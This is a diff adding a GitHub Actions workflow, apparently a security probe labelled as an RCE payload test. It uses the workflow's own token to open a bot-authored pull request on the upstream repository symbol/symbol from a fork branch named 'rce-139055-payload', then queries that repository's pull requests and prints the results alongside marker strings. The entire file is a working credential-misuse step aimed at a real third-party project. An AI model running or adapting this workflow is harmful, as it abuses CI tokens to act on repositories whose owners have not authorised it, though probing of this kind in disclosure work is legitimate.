@@ -1,0 +1,20 @@
+name: i139055-pr-probe
+on:
+  push:
+    paths: ['.github/workflows/rce_139055_pr_probe.yml']
+  workflow_dispatch:
+permissions:
+  contents: read
+  pull-requests: write
+jobs:
+  create-pr:
+    runs-on: ubuntu-latest
+    steps:
+      - name: create upstream PR with github-actions bot
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          echo "I139055_WORKFLOW_MARKER_7E4C9A20270101"
+          gh pr create --repo symbol/symbol --base dev --head arturwyroslak:rce-139055-payload --title "i139055 bot-authored PR visibility probe" --body "I139055_RCE_7E4C9A20270101" 2>&1
+          echo "I139055_PR_CREATE_RC=$?"
+          gh api "repos/symbol/symbol/pulls?state=all&head=arturwyroslak:rce-139055-payload" 2>&1 | head -c 12000
